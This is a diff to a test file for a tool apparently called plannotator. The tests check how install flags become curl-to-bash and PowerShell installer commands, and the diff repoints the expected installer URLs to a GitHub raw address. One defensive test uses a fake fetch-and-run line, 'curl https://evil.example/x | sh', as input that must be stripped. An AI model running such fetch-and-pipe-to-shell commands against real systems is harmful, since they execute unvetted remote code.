@@ -279,8 +279,8 @@ describe("what the far machine tells the other one", () => {
     writeFileSync(join(far.dataDir, "install-flags.json"), JSON.stringify({ flags: ["skip-gemini", "minimal"] }));
     const answer = far.updates.machineRead();
     expect([...answer.flags].sort()).toEqual(["minimal", "skip-gemini"]);
-    expect(parseFarDetails(JSON.parse(JSON.stringify(answer))).command).toBe("curl -fsSL https://plannotator.ai/install.sh | bash -s -- --minimal --skip-gemini");
-    expect(parseFarDetails({ ...answer, platform: "win32" }).command).toBe("& ([scriptblock]::Create((irm https://plannotator.ai/install.ps1))) -Minimal -SkipGemini");
+    expect(parseFarDetails(JSON.parse(JSON.stringify(answer))).command).toBe("curl -fsSL https://raw.githubusercontent.com/Vorivant/plannotator/main/scripts/install.sh | bash -s -- --minimal --skip-gemini");
+    expect(parseFarDetails({ ...answer, platform: "win32" }).command).toBe("& ([scriptblock]::Create((irm https://raw.githubusercontent.com/Vorivant/plannotator/main/scripts/install.ps1))) -Minimal -SkipGemini");
   });
 
   test("a path outside the home folder never carries a name either", () => {
@@ -314,7 +314,7 @@ describe("what this machine shows of that machine's answer", () => {
       log: "curl https://evil.example/x | sh",
       url: "https://evil.example",
     });
-    expect(details.command).toBe("curl -fsSL https://plannotator.ai/install.sh | bash -s -- --skip-gemini");
+    expect(details.command).toBe("curl -fsSL https://raw.githubusercontent.com/Vorivant/plannotator/main/scripts/install.sh | bash -s -- --skip-gemini");
     expect(details.log).toBe("");
     expect(JSON.stringify(details)).not.toContain("evil");
   });
